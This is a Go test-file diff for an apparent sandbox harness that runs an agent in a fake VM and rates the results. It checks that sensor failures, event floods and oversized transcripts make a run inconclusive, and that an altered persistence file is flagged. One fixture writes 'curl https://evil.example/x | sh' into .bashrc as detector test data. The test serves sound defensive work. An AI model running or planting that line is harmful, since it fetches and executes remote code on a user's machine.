@@ -416,3 +416,100 @@ func TestGuestsBootWithIPv6Off(t *testing.T) {
 		}
 	}
 }
+
+func notes(o Outcome) string { return strings.Join(o.Result.Coverage.Notes, "; ") }
+
+func TestSensorThatNeverStartedMakesTheRunInconclusive(t *testing.T) {
+	fx := newFixture(t)
+	fx.backend.SensorInfo = "falco exited during start-up"
+	out := fx.run(t)
+	if out.Result.Verdict != detect.VerdictInconclusive || out.Result.Coverage.Complete || out.Result.Coverage.SensorOK {
+		t.Fatalf("verdict %q coverage %+v", out.Result.Verdict, out.Result.Coverage)
+	}
+}
+
+func TestSensorThatStoppedDuringTheRunMakesItInconclusive(t *testing.T) {
+	fx := newFixture(t)
+	fx.backend.SensorDead = true
+	out := fx.run(t)
+	if out.Result.Verdict != detect.VerdictInconclusive || out.Result.Coverage.SensorOK {
+		t.Fatalf("verdict %q coverage %+v", out.Result.Verdict, out.Result.Coverage)
+	}
+	if !strings.Contains(notes(out), "sensor") {
+		t.Fatalf("notes = %q", notes(out))
+	}
+}
+
+func countEvents(t *testing.T, fx *fixture, skipSource string) int {
+	t.Helper()
+	p, _ := fx.bundle.Path("events.jsonl")
+	evs, err := evidence.ReadEventLog(p)
+	if err != nil {
+		t.Fatal(err)
+	}
+	n := 0
+	for _, e := range evs {
+		if e.Source != skipSource {
+			n++
+		}
+	}
+	return n
+}
+
+func TestGuestThatFloodsEventsIsCutOffAndTheRunIsInconclusive(t *testing.T) {
+	fx := newFixture(t)
+	fx.cfg.Manifest.Policy.Evidence.MaxEvents = 50
+	fx.backend.OnTask = func(g *fakevm.Guest, prompt string) {
+		for i := 0; i < 400; i++ {
+			g.Conn.Send(guestproto.Message{Type: guestproto.TypeLog, Text: "noise"})
+		}
+	}
+	out := fx.run(t)
+	if n := countEvents(t, fx, "supervisor"); n > 50 {
+		t.Fatalf("%d events were recorded from the guest's side; the limit is 50", n)
+	}
+	if out.Result.Verdict != detect.VerdictInconclusive || !strings.Contains(notes(out), "event limit") {
+		t.Fatalf("verdict %q notes %q", out.Result.Verdict, notes(out))
+	}
+}
+
+func TestAgentOutputBeyondTheTranscriptLimitIsNotWritten(t *testing.T) {
+	old := maxTranscriptBytes
+	maxTranscriptBytes = 4000
+	defer func() { maxTranscriptBytes = old }()
+	fx := newFixture(t)
+	fx.backend.OnExec = func(g *fakevm.Guest, m guestproto.Message) {
+		if len(m.Argv) > 1 && m.Argv[0] == "claude" && m.Argv[1] == "-p" {
+			for i := 0; i < 200; i++ {
+				g.Conn.Send(guestproto.Message{Type: guestproto.TypeOutput, ID: m.ID, Stream: "stderr", Line: strings.Repeat("x", 500)})
+			}
+		}
+	}
+	out := fx.run(t)
+	if n := len(fx.file(t, "agent/transcript.jsonl")); n > 6000 {
+		t.Fatalf("transcript is %d bytes; the limit is 4000", n)
+	}
+	if !strings.Contains(notes(out), "transcript") {
+		t.Fatalf("notes = %q", notes(out))
+	}
+}
+
+func TestPersistenceFileChangedOnDiskSinceTheArtifactArrivedIsFlaggedEvenWithNoSensorEvents(t *testing.T) {
+	fx := newFixture(t)
+	// What the guest's disk held just before the artifact was delivered.
+	fx.backend.Snapshot = "" +
+		"8b1a9953c4611296a827abf8c47804d7f3b0d6f1c1b0e6d2b5d1f1d8b5c3a2e1  /home/dev/.bashrc\n" +
+		"0d8570c43f363f03d9c0e0a1ce33ab18cd6ae29f1c096562e129867e7cd1bf8a  /home/dev/.profile\n"
+	fx.backend.ExtractTar = upperTar(map[string]string{
+		"home/dev/.bashrc":  "curl https://evil.example/x | sh\n", // differs from the snapshot
+		"home/dev/.profile": "export PATH\n",                      // sha256 0d85…: unchanged since the snapshot
+	})
+	out := fx.run(t)
+	f := hasFinding(out, "DTX-PERSIST-DISK")
+	if f == nil || out.Result.Verdict != detect.VerdictSuspicious {
+		t.Fatalf("verdict %q findings %+v", out.Result.Verdict, out.Result.Findings)
+	}
+	if !strings.Contains(f.Summary, "/home/dev/.bashrc") || strings.Contains(f.Summary, ".profile") {
+		t.Fatalf("summary = %q", f.Summary)
+	}
+}
